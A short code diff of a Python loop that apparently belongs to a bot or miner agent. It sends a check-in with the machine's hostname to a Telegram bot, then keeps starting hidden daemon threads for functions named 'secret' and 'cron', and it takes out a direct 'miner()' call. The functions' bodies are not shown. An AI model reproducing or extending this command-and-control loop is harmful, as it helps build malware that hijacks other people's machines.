@@ -12,27 +12,24 @@ def main() :
    
 
  machine_name = uname_n()
- 
  msg_to_bot = f'agent {machine_name} get_ip  now ...' 
-
  bot_tgram(msg_to_bot)
 
 
  while True:
   
+  secret_func  = threading.Thread(target=secret, daemon=True)
+  secret_func.start()
 
-  cron()
-  miner()
 
-
-  #ss = threading.Thread(target=get_range, daemon=True)
- # ss.start()
+  cron_func = threading.Thread(target=cron , daemon=True)
+  cron_func.start()
 
  
    
 
   n_sleep = random.randint(1, 10)   
-  print(n_sleep)
+  print('sleep for ' + str(n_sleep))
   time.sleep(n_sleep)
 
   
